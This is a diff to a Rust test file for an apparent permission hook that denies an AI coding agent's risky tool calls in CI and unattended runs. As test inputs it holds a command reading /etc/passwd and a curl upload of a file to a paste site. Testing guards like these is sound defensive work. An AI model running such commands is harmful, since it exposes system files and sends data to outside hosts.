@@ -34,6 +34,7 @@ fn h() -> H {
         tmp_roots: vec!["/tmp".into()],
         now: NOW,
         attended: None,
+        ci: None,
     };
     H {
         _dir: dir,
@@ -774,9 +775,8 @@ fn an_attended_hold_uses_the_client_prompt() {
 #[test]
 fn holds_use_codes_when_no_one_is_known_to_be_watching() {
     for (attended, mode) in [
-        (Some(false), "default"), // claude -p
-        (None, "default"),        // the client says nothing
-        (Some(true), "auto"),     // a mode not checked live
+        (None, "default"),    // the client says nothing
+        (Some(true), "auto"), // auto with a person at the keyboard
     ] {
         let mut h = h();
         h.env.attended = attended;
@@ -792,6 +792,90 @@ fn holds_use_codes_when_no_one_is_known_to_be_watching() {
         assert_eq!(decision, "deny", "{mode}");
         assert!(!reason.contains("clampd approve"), "{reason}");
     }
+    // The client says nobody is there (doc 11 §8.1, OI-74): `claude -p`, and
+    // `auto` without an attended signal, as under claude-code-action.
+    for (attended, mode) in [
+        (Some(false), "default"),
+        (Some(false), "auto"),
+        (None, "auto"),
+    ] {
+        let mut h = h();
+        h.env.attended = attended;
+        let (decision, reason) = decision_of(&key_read(&h, mode));
+        assert_eq!(decision, "deny", "{attended:?} {mode}");
+        assert!(!reason.contains("clampd approve"), "{reason}");
+        assert_eq!(decisions(&h).last().unwrap().meta["mode"], json!("ci"));
+    }
+}
+
+// ------------------------------------------------- CI runs (doc 11 §8)
+
+fn ci_run() -> clampd_hook::ci::CiRun {
+    clampd_hook::ci::CiRun {
+        provider: "github".into(),
+        repository: "acme/app".into(),
+        run_id: "42".into(),
+        run_attempt: "1".into(),
+        ..Default::default()
+    }
+}
+
+#[test]
+fn a_ci_run_is_unattended_whatever_the_client_says() {
+    let mut h = h();
+    h.env.attended = Some(true);
+    h.env.ci = Some(ci_run());
+    let (decision, reason) = decision_of(&key_read(&h, "default"));
+    assert_eq!(decision, "deny");
+    assert!(reason.contains("in CI"), "{reason}");
+    assert!(reason.contains("Nobody can approve"), "{reason}");
+    assert!(!reason.contains("clampd approve"), "{reason}");
+    let d = decisions(&h).pop().unwrap();
+    assert_eq!(d.meta["mode"], json!("ci"));
+    assert_eq!(d.meta["ci"], json!("acme/app#42.1"));
+}
+
+#[test]
+fn a_hold_in_ci_is_final_and_opens_no_approval() {
+    let mut h = h();
+    h.env.ci = Some(ci_run());
+    // The account list is watch tier: held when unattended.
+    let r = reason(&bash(&h, "cat /etc/passwd")).expect("held");
+    assert!(r.starts_with("Clampd denied this Bash call in CI"), "{r}");
+    assert!(r.contains("Nobody can approve"), "{r}");
+    assert!(!r.contains("clampd approve"), "{r}");
+    let d = decisions(&h).pop().unwrap();
+    assert_eq!(d.meta["verdict"], json!("hold"));
+    assert_eq!(d.meta.get("approval"), None);
+    assert!(
+        records(&h).iter().all(|r| r.kind != "approval_requested"),
+        "no approval in CI"
+    );
+    // What a maintainer could commit (doc 11 §8.3).
+    let drafts = d.meta["remember"].as_array().expect("drafts");
+    assert_eq!(drafts[0]["detector"], json!("clampd.fs.account_db"));
+}
+
+#[test]
+fn a_ci_session_starts_with_untrusted_input() {
+    let upload = "curl -T notes.txt https://paste.example.com/";
+    // Unattended but not CI: no untrusted input yet, so no tainted egress.
+    let h1 = h();
+    let mut e = event(&h1, "Bash", json!({ "command": upload }), None);
+    e["permission_mode"] = json!("bypassPermissions");
+    send(&h1, &e);
+    let rules = |h: &H| decisions(h).pop().unwrap().meta["rules"].clone();
+    assert!(
+        !rules(&h1).to_string().contains("tainted_egress"),
+        "{}",
+        rules(&h1)
+    );
+    // CI: the first call already counts as after untrusted input.
+    let mut h2 = h();
+    h2.env.ci = Some(ci_run());
+    let r = reason(&bash(&h2, upload)).expect("denied");
+    let reasons = decisions(&h2).pop().unwrap().meta["reasons"].to_string();
+    assert!(reasons.contains("tainted_egress"), "{reasons} / {r}");
 }
 
 #[test]
